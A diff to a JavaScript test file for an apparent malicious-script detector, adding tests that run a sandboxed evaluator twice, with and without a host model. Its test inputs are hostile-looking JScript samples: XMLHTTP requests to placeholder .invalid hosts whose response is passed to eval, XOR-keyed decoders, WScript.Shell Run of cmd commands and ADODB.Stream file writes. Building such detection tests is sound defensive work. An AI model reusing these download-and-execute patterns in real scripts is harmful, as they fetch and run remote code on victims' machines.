@@ -19,11 +19,19 @@ const facts = require('../helpers/load-bundle.js');
 // (Values made in the loader's realm, as plain data: `deepEqual` compares
 // prototypes.)
 const plain = (v) => JSON.parse(JSON.stringify(v));
+// (`opts.model`: false, the first evaluation alone; 'only', the host
+// model's alone; else both, as every caller runs them: JsEval.run.)
 function run(src, opts) {
   const b = SE.makeBudget(opts && opts.budget);
-  const r = plain(L.JsEval.run([src], b, null, { self: opts && opts.self ? new TextEncoder().encode(src) : null, page: !!(opts && opts.page) })[0]);
+  const o = { self: opts && opts.self ? new TextEncoder().encode(src) : null, page: !!(opts && opts.page) };
+  if (opts && 'model' in opts) o.model = opts.model;
+  const r = plain(L.JsEval.run([src], b, null, o)[0]);
   return { r, b, said: plain(SE.statements(r).map(s => s.text)) };
 }
+// The layers the host model's own evaluation runs: what the model
+// itself knows of a value. (The run's layers are the first evaluation's,
+// then those only the model found.)
+const modelLayers = (t) => run(t, { model: 'only' }).r.layers.map(l => l.text || l.code);
 async function scan(src) {
   const d = new L.EncodedContentDetector();
   const bytes = new TextEncoder().encode(src);
@@ -201,7 +209,10 @@ test('a polling loop on an asynchronous request ends, and Sleep is not counted a
   const { r, b, said } = run(src);
   assert.equal(r.stopped, null);
   assert.ok(b.steps < 200000, String(b.steps));
-  assert.ok(!r.counts.notModeled.some(([n]) => /Sleep/.test(n)));
+  // (In the model's evaluation. The first, which has no model, counts it,
+  // as it does a host call it does not have.)
+  assert.ok(!r.model.counts.notModeled.some(([n]) => /Sleep/.test(n)));
+  assert.ok(r.counts.notModeled.some(([n]) => /Sleep/.test(n)));
   assert.equal(said.length, 1);
 });
 
@@ -668,7 +679,9 @@ test('finding: a flow behind a check is rated by its form, high; the finding say
 });
 
 test('a member the model does not have on a built-in is not known, never undefined; one certainly absent from an object known whole is', () => {
-  const typeOf = (e) => run('eval("x=" + typeof (' + e + '));').r.layers.map(l => l.text || l.code);
+  // (What the model's own evaluation knows: the run's layers are the
+  // first evaluation's, which answers as it does without the model.)
+  const typeOf = (e) => modelLayers('eval("x=" + typeof (' + e + '));');
   for (const e of ['(function () { return arguments.callee; })()', '(function f() { return f.caller; })()', '(function f() { return f.arguments; })()',
     'RegExp.$1', 'RegExp.input', 'RegExp.lastMatch', 'Number.MAX_VALUE', 'Number.NaN', 'Number.POSITIVE_INFINITY', 'Number.EPSILON', 'Math.tan', 'Math.exp',
     '"abc".localeCompare', '"abc".anchor', '(5).toPrecision', '[].lastIndexOf', '[].findIndex', 'parseInt.length', '(function (a, b) { }).bind(null).name',
@@ -678,7 +691,7 @@ test('a member the model does not have on a built-in is not known, never undefin
   // (Nor what the model does not follow of a built-in object: its tag,
   // its names, whether a member can be deleted.)
   for (const e of ['"" + Math', 'Object.keys(Math).length', 'delete Math.PI', 'Object.assign({}, Math).floor']) {
-    assert.deepEqual(run('eval("x=" + (' + e + '));').r.layers.map(l => l.text || l.code), [], e);
+    assert.deepEqual(modelLayers('eval("x=" + (' + e + '));'), [], e);
   }
   // Certainly absent from what the script made, or past a string's end.
   for (const e of ['({}).foo', '(function () { }).foo', '"abc"[5]', '[1][3]', "''.twice", "['a', 'b'][1.5]", '(5).foo', 'Math.foo', '"tw" in Math']) assert.deepEqual(typeOf(e), [e === '"tw" in Math' ? 'x=boolean' : 'x=undefined'], e);
@@ -692,7 +705,8 @@ test('a member the model does not have on a built-in is not known, never undefin
 });
 
 test('a regular expression\'s lastIndex set to a value not known is not known, nor what a global one finds from it', () => {
-  const lay = (t) => run(t).r.layers.map(l => l.text || l.code);
+  // (In the model's own evaluation, as above.)
+  const lay = modelLayers;
   assert.deepEqual(lay('var re = /a/g; re.lastIndex = WScript.Arguments.length; eval("x=" + re.test("aaa"));'), []);
   assert.deepEqual(lay('var re = /a/g; re.lastIndex = WScript.Arguments.length; eval("x=" + re.lastIndex);'), []);
   assert.deepEqual(lay('var re = /a/g; if (WScript.Arguments.length) re.lastIndex = 5; eval("x=" + re.test("aaa"));'), []);
@@ -933,7 +947,10 @@ test('memory: what the files hold is charged to the budget, kept up to a cap, an
   const big = "var c = '0123456789abcdef'; while (c.length < 65536) c += c;\n";
   const src = big + "var f = new ActiveXObject('Scripting.FileSystemObject'); for (var i = 0; i < 200; i++) { var t = f.CreateTextFile('C:\\\\t\\\\f' + i + '.txt', true); t.Write(c); t.Close(); }";
   const { r, b } = run(src);
-  assert.ok(b.mem >= 4 * 1024 * 1024, String(b.mem));
+  // (What the model's evaluation held at its end; given back after it,
+  // the budget holds what the first evaluation left.)
+  assert.ok(r.model.mem >= 4 * 1024 * 1024, String(r.model.mem));
+  assert.ok(b.mem < r.model.mem, String(b.mem));
   assert.ok(r.worldMore.fileText > 0, JSON.stringify(r.worldMore));
   // Many small writes to one file: steps, not time, bound them.
   const t0 = Date.now();
@@ -950,7 +967,10 @@ test('names: a versioned ProgID, eval as a value (`(0, eval)`, `this["eval"]`)',
   assert.equal(run("var x = new ActiveXObject('MSXML2.XMLHTTP.6.0'); x.open('GET', 'http://dl.example.invalid/next', false); x.send(); eval(x.responseText);").said.length, 1);
   assert.equal(run(XHR + '(0, eval)(x.responseText);').said[0], 'the answer to GET http://dl.example.invalid/next is run as code (eval)');
   assert.equal(run(XHR + 'this["eval"](x.responseText);').said[0], 'the answer to GET http://dl.example.invalid/next is run as code (eval)');
-  assert.deepEqual(run('var r = (0, eval)("1 + 1"); var t = typeof eval;').r.layers.map(l => l.text || l.code), ['1 + 1']);
+  // (`eval` as a value is the model's evaluation's: it adds the layer
+  // where it runs, after a host object here.)
+  assert.deepEqual(modelLayers('var r = (0, eval)("1 + 1"); var t = typeof eval;'), ['1 + 1']);
+  assert.deepEqual(run('new ActiveXObject("WScript.Shell"); var r = (0, eval)("1 + 1");').r.layers.map(l => l.text || l.code), ['1 + 1']);
 });
 
 test('a program that is one of a few paths is shown as it is known; the file it is handed is named', () => {
@@ -983,7 +1003,7 @@ test('hostile: long command lines, wildcards and versioned names take time in pr
   // (The loop is cut short: what it wrote is not known, the files kept
   // too, and the evaluation goes on after it as it would without the
   // model, or the steps stop it.)
-  assert.ok(vague.r.counts.loopsCut > 0 || /step budget/.test(String(vague.r.stopped)), String(vague.r.stopped));
+  assert.ok(vague.r.model.counts.loopsCut > 0 || /step budget/.test(String(vague.r.model.stopped)), String(vague.r.model.stopped));
   // A ProgID with a long tail of versions.
   run("var o = new ActiveXObject('WScript.Shell' + new Array(20000).join('.0')); o.Run('x');");
   assert.ok(Date.now() - t0 < 4000, String(Date.now() - t0));
@@ -1106,6 +1126,9 @@ test('a path\'s key: text the script writes never reads as a part not known; the
 });
 
 test('values: NaN and Infinity are numbers; a regular expression\'s inherited members are not its flags; a string known in part is a string', () => {
+  // (In the model's own evaluation: the first answers as it does without
+  // the model, and its layer stands.)
+  const layersOf = modelLayers;
   const typeOf = (e) => layersOf('eval("x=" + typeof (' + e + '));');
   assert.deepEqual(typeOf('NaN'), ['x=number']);
   assert.deepEqual(layersOf('eval("x=" + typeof NaN + typeof Infinity);'), ['x=numbernumber']);
@@ -1197,15 +1220,182 @@ const LOSS_SHAPES = [
   ['the catch of a wait', 'try { WScript.Sleep(100); } catch (e) { ' + MARK_CODES + ' }'],
 ];
 
-test('layers kept: every shape that lost its layer while the model steered the evaluation has it, and its finding', async () => {
-  for (const [name, src] of LOSS_SHAPES) {
-    assert.ok(run(src).r.layers.some(l => l.code === MARK), name);
-    // (The finding: the layer run as code, critical, as without the model.)
+// Shapes on which something the host model has decided a course the first
+// evaluation does not take, and the layer on the course it left was lost:
+// a value the model answers with (what a file the script wrote holds, what
+// `Run` or `Echo` return, an object where there was none, a member read
+// in another case, a path built of literals), a handler the model calls
+// (the functions it calls, one that sends again, one at each of many
+// sends), a call the model takes not to throw, `typeof` of a global the
+// model lacks. Each written with the marker payload.
+const HOST2 = 'var fso = new ActiveXObject("Scripting.FileSystemObject"), sh = new ActiveXObject("WScript.Shell");\n';
+const XOR_KEYED = JSON.stringify(Array.from(MARK).map((c, k) => String.fromCharCode(c.charCodeAt(0) ^ 'undefined'.charCodeAt(k % 9))).join(''));
+const HOST_SHAPES = [
+  ['x-d01 AtEndOfStream of a file the script wrote', HOST2 + 'var p = "C:\\\\t\\\\v.txt"; var f = fso.CreateTextFile(p, true); f.Close();\nif (!fso.OpenTextFile(p, 1).AtEndOfStream) ' + MARK_CODES],
+  ['x-d04 ReadLine of a file another program rewrote', HOST2 + 'var p = "C:\\\\t\\\\v.txt"; var f = fso.CreateTextFile(p, true); f.WriteLine("1"); f.Close();\nsh.Run("cmd /c echo 2> C:\\\\t\\\\v.txt", 0, true);\nif (fso.OpenTextFile(p, 1).ReadLine() == "2") ' + MARK_CODES],
+  ['x-d10 the length of the script\'s own text', HOST2 + 'if (fso.OpenTextFile(WScript.ScriptFullName, 1).ReadAll().length > 99999) ' + MARK_CODES],
+  ['x-a01 what Run returns', HOST2 + 'if (sh.Run("cmd /c ping -n 1 a.example.invalid", 0) != 0) ' + MARK_CODES],
+  ['x-b01 what Echo returns', 'if (WScript.Echo("x") !== undefined) ' + MARK_CODES],
+  ['x-c01 the object Exec gives', 'var sh = new ActiveXObject("WScript.Shell"); var e = sh.Exec("cmd /c ver"); if (!e) ' + MARK_CODES],
+  ['x-e01 a member read in another case', 'var sh = new ActiveXObject("WScript.Shell"); sh.Mode = 1; if (sh.mode != 1) ' + MARK_CODES],
+  ['x-f01 BuildPath of literals', 'var fso = new ActiveXObject("Scripting.FileSystemObject"); if (fso.BuildPath("C:\\\\t", "a") != "C:\\\\t\\\\a") ' + MARK_CODES],
+  ['x-h1 a function the handler calls, keyed after the send', DEC + 'function g() { eval(dec(KEY)); }\nvar done = false; var x = new ActiveXObject("MSXML2.XMLHTTP");\nx.onreadystatechange = function () { if (!done) g(); };\n'
+    + 'x.open("GET", "http://a.example.invalid/", false); x.send();\ndone = true; var KEY = ' + MARK_HEX + ';'],
+  ['x-h2 a handler that sends again, twice', 'var x = new ActiveXObject("MSXML2.XMLHTTP");\nx.onreadystatechange = function () { x.open("GET", "http://a.example.invalid/", false); x.send(); x.open("GET", "http://a.example.invalid/", false); x.send(); };\n'
+    + 'x.open("GET", "http://a.example.invalid/", false); x.send();\n' + MARK_CODES],
+  ['x-h3 a handler that retries', 'var x = new ActiveXObject("MSXML2.XMLHTTP");\nx.onreadystatechange = function () { if (x.status != 200) { x.open("GET", "http://a.example.invalid/1", false); x.send(); } };\n'
+    + 'x.open("GET", "http://c.example.invalid/0", false); x.send();\n' + MARK_CODES],
+  ['u1 a handler with a loop, at each of 2,000 sends', 'for (var i = 0; i < 2000; i++) { var x = new ActiveXObject("MSXML2.XMLHTTP"); x.onreadystatechange = function () { for (var j = 0; j < 1000; j++); }; x.open("GET", "http://h.example.invalid/p", false); x.send(); }\n' + MARK_CODES],
+  ['x-t01 open in lower case, in a try', 'var s = new ActiveXObject("ADODB.Stream"); try { s.open(); } catch (e) { ' + MARK_CODES + ' }'],
+  ['x-t04 CreateObject of a name not known, in a try', 'var k = WScript.Arguments(0); try { var o = WScript.CreateObject(k); } catch (e) { ' + MARK_CODES + ' }'],
+  ['x-t06 savetofile in lower case, in a try', 'var s = new ActiveXObject("ADODB.Stream"); s.Open(); try { s.savetofile("C:\\\\t\\\\a.bin", 2); } catch (e) { ' + MARK_CODES + ' }'],
+  ['g typeof JSON as the key', 'function d(s, k) { var o = ""; for (var i = 0; i < s.length; i++) o += String.fromCharCode(s.charCodeAt(i) ^ k.charCodeAt(i % k.length)); return o; }\neval(d(' + XOR_KEYED + ', typeof JSON));'],
+];
+
+// The first evaluation alone (`model: false`) holds none of the host
+// model: it is the evaluator as it is without it, and its result is the
+// run's text, layers, resolved strings, stop and counts. The host model's
+// evaluation runs after it and only adds: what the script reaches and
+// needs, and a layer only it found, after the first's.
+test('two evaluations: each shape has its layer and its finding without the model, and the result with the model has all of the result without', async () => {
+  for (const [name, src] of HOST_SHAPES.concat(LOSS_SHAPES)) {
+    const off = run(src, { model: false }).r, on = run(src).r;
+    assert.deepEqual(Object.keys(off).sort(), ['computedKeys', 'counts', 'layers', 'resolved', 'stopped', 'text'], name);
+    assert.ok(off.layers.some(l => l.code === MARK), name);
+    assert.equal(on.text, off.text, name);
+    assert.equal(on.stopped, off.stopped, name);
+    assert.equal(on.computedKeys, off.computedKeys, name);
+    assert.deepEqual(on.counts, off.counts, name);
+    assert.deepEqual(on.layers.slice(0, off.layers.length), off.layers, name);
+    assert.deepEqual(on.resolved.slice(0, off.resolved.length), off.resolved, name);
+    // (The finding: the layer run as code, critical.)
     const encs = [];
     const walk = (fs) => { for (const f of fs || []) { if (!f) continue; encs.push(f.encoding + ':' + f.severity); walk(f.innerFindings); } };
     walk(await scan(src));
     assert.ok(encs.includes('JScript eval:critical'), name + ' ' + encs.join(','));
   }
+});
+
+test('two evaluations: the second runs on what the first left of the budget, gives its memory back, and says when it did not run or ended early', () => {
+  const src = HOST2 + 'var p = fso.BuildPath("C:\\\\t", "a.txt"); WScript.Echo(p);\n' + XHR + 'eval(x.responseText);';
+  const off = run(src, { model: false }), on = run(src);
+  // The rewrite is the first's: a path only the model knows stays as
+  // written. The statement is the second's.
+  assert.equal(on.r.text, off.r.text);
+  assert.match(on.r.text, /WScript\.Echo\(p\)/);
+  assert.deepEqual(on.said, ['the answer to GET http://dl.example.invalid/next is run as code (eval)']);
+  assert.deepEqual(off.said, []);
+  assert.equal(on.r.model.ran, true);
+  assert.equal(on.r.model.stopped, null);
+  assert.ok(on.b.steps > off.b.steps, on.b.steps + ' ' + off.b.steps);
+  assert.equal(on.b.mem, off.b.mem);
+  // Nothing of the host model met: the second does not run, and spends
+  // nothing.
+  const quiet = 'var a = "ht" + "tp://marker.example.invalid/"; document.title = a; var e = (0, eval)("1 + 1");';
+  const q = run(quiet), q0 = run(quiet, { model: false });
+  assert.equal(q.r.model.skipped, true);
+  assert.equal(q.r.model.ran, false);
+  assert.equal(q.b.steps, q0.b.steps);
+  assert.deepEqual(q.r.layers, q0.r.layers);
+  // A page's `onload` handler is the model's too.
+  assert.equal(run('function go() { var a = 1; } window.onload = go;', { page: true }).r.model.ran, true);
+  assert.equal(run('function go() { var a = 1; } window.onload = go;').r.model.skipped, true);
+  // A few steps left after the first: the second ends early and says so;
+  // the first's result stands.
+  const tight = run(src, { budget: { maxSteps: off.b.steps + 5 } });
+  assert.equal(tight.r.stopped, null);
+  assert.equal(tight.r.text, off.r.text);
+  assert.deepEqual(tight.r.layers, off.r.layers);
+  assert.match(String(tight.r.model.stopped), /step budget/);
+  assert.deepEqual(tight.said, []);
+  // The first spends the budget: the second does not run, and says so.
+  const none = run(src, { budget: { maxSteps: Math.floor(off.b.steps / 2) } });
+  assert.match(String(none.r.stopped), /step budget/);
+  assert.equal(none.r.model.ran, false);
+  assert.match(none.r.model.stopped, /^not run: step budget/);
+  // Said in the report's Evaluation facts, with nothing else to list.
+  const d = new L.EncodedContentDetector();
+  const cand = Object.assign({ lang: 'js' }, tight.r);
+  d._scriptEvalKeepBehaviour(cand, Object.assign([], { left: 0 }));
+  const kept = d._scriptEvalBudget().behaviours;
+  assert.equal(kept.length, 1);
+  assert.match(kept[0].evaluation.stopped, /step budget/);
+  const RF = facts.loadModules(['src/constants.js', 'src/report-facts.js'], { expose: ['ReportFacts'] }).ReportFacts;
+  const b0 = plain(d._scriptEvalBehaviour(Object.assign({ lang: 'js' }, none.r), Object.assign([], { left: 0 })));
+  const g = Object.fromEntries(plain(RF.collect({ scriptBehaviour: [b0] }, {}).groups).map(x => [x.key, x]));
+  assert.ok(g['script.evaluation'].pairs.some(([k, v]) => k === 'Stopped' && /^not run: step budget/.test(v)), JSON.stringify(g['script.evaluation']));
+});
+
+test('two evaluations: the second reads the programs again; what it notes on them, the functions it calls and the handlers it runs reach nothing of the first', () => {
+  // A handler the model runs replaces a table the payload reads: the
+  // first evaluation never runs it, and the layer is the first's.
+  const src = DEC + 'var tb = [' + MARK_HEX + ']; var x = new ActiveXObject("MSXML2.XMLHTTP");\nx.onreadystatechange = function () { tb[0] = "00"; };\nx.open("GET", "http://a.example.invalid/", false); x.send();\neval(dec(tb[0]));';
+  const off = run(src, { model: false }).r, on = run(src).r;
+  assert.ok(off.layers.some(l => l.code === MARK));
+  assert.deepEqual(on.layers.slice(0, off.layers.length), off.layers);
+  assert.equal(on.text, off.text);
+  // The programs handed in already read are the first's alone: the
+  // second reads its own, and the list handed in is emptied.
+  const b = SE.makeBudget();
+  const progs = [L.JsEval.parseProgram(src, b)];
+  const r = plain(L.JsEval.run([src], b, progs)[0]);
+  assert.equal(progs.length, 0);
+  assert.equal(r.text, on.text);
+  assert.deepEqual(r.layers, on.layers);
+  // A layer only the model found comes after the first's, once.
+  const self = '// eval("var u = 1;")\nvar fso = new ActiveXObject("Scripting.FileSystemObject"); var t = fso.OpenTextFile(WScript.ScriptFullName, 1).ReadLine();\neval(t.substr(3));\n' + MARK_CODES;
+  const s0 = run(self, { model: false, self: true }).r, s1 = run(self, { self: true }).r;
+  assert.deepEqual(s1.layers.slice(0, s0.layers.length), s0.layers);
+  assert.ok(s1.layers.length > s0.layers.length, JSON.stringify(s1.layers.map(l => l.code)));
+  assert.equal(s1.layers.filter(l => l.code === MARK).length, 1);
+});
+
+test('a number, or a number\'s text, that the script\'s own callback returns carries none of the answer; a character it makes does', async () => {
+  const T = "var t = x.responseText; var sh = new ActiveXObject('WScript.Shell');\n";
+  for (const t of [
+    'var n = t.split(",").map(Number).reduce(function (a, b) { return a + b; }, 0); sh.Run("timeout /t " + n, 0, true);',
+    'var a = t.split(",").map(Number).sort(function (p, q) { return p - q; }); sh.Run("timeout /t " + a[0], 0, true);',
+    'var a = t.split(",").map(s => +s); sh.Run("timeout /t " + a[0], 0, true);',
+    'var a = t.split(",").map(parseFloat); sh.Run("timeout /t " + a.map(function (v) { return v.toFixed(0); }).join(""), 0, true);',
+    'var m = t.split(";").map(function (r) { return r.split(",").map(Number); }); sh.Run("timeout /t " + m[0][0], 0, true);',
+    'function num(s) { return parseInt(s, 10); } var a = t.split(",").map(num); sh.Run("timeout /t " + a[1], 0, true);',
+  ]) {
+    assert.deepEqual(run(XHR + T + t).said, [], t);
+    const f = evalFinding(await scan(XHR + T + t));
+    assert.ok(!f || !f.iocs.some(i => i.type === PATTERN), t);
+  }
+  // A callback that makes characters, on every path or on one of them,
+  // or text of what it is handed: the answer's content.
+  const A = 'the answer to GET http://dl.example.invalid/next is decoded by this script and run as code (eval)';
+  for (const t of [
+    'eval(t.split(",").map(function (c) { return String.fromCharCode(c); }).join(""));',
+    'eval(t.split(",").map(Number).map(function (c) { return String.fromCharCode(c ^ 3); }).join(""));',
+    'eval(t.split(",").map(Number).reduce(function (a, c) { return a + String.fromCharCode(c); }, ""));',
+    'var mode = WScript.Arguments.length; eval(t.split(",").map(Number).map(function (c) { return mode ? String.fromCharCode(c) : c + 1; }).join(""));',
+    // (What it gives rests on what the script holds when it is asked.)
+    'var mode = 0; function cb(c) { return mode ? String.fromCharCode(c) : c + 1; } var n = t.split(",").map(Number); var a = n.map(cb); mode = 1; eval(n.map(cb).join(""));',
+    'eval(t.split(",").map(function (s) { return s.substr(1); }).join(""));',
+  ]) assert.deepEqual(run(XHR + T + t).said, [A], t);
+});
+
+test('hostile: a callback run to see what it gives writes nothing, lists nothing, and ends', () => {
+  const T = "var t = x.responseText; var sh = new ActiveXObject('WScript.Shell');\n";
+  // What it writes is not kept (the model's own evaluation: `n` is as it
+  // is where the callback is not followed).
+  assert.deepEqual(modelLayers(XHR + T + 'var n = 0; var a = t.split(",").map(function (v) { n++; return +v; }); eval("x=" + n);'), ['x=0']);
+  // A host object it reaches ends it: the call is listed once, where the
+  // callback is visited as a function nothing called.
+  const h = run(XHR + T + 't.split(",").map(function (v) { sh.Run("calc " + v); return 1; });').r;
+  const runs = h.effects.filter(e => e.api === 'WScript.Shell.Run');
+  assert.equal(runs.length, 1, JSON.stringify(h.effects));
+  assert.equal(runs[0].when, 'uncalled');
+  // One that never ends, one inside another, one that hands itself on,
+  // in a loop: the steps of one are capped, and the budget holds.
+  const t0 = Date.now();
+  const big = run(XHR + T + 'var n = 0; function self(v) { return t.split(",").map(self); }\n'
+    + 'for (var k = 0; k < 100000; k++) { var a = t.split(",").map(function (s) { return t.split(";").map(function (r) { for (;;) n++; }); }); var b = t.split(",").map(Number).reduce(function (p, q) { while (p) q++; return p + q; }, 0); var c = t.split(",").map(self); }');
+  assert.ok(Date.now() - t0 < 4000, String(Date.now() - t0));
+  assert.ok(big.b.steps <= big.b.maxSteps + 70000, String(big.b.steps));
 });
 
 test('a number carries none of the answer out of a container: map(Number), a lost array\'s or object\'s join, toString and items', async () => {
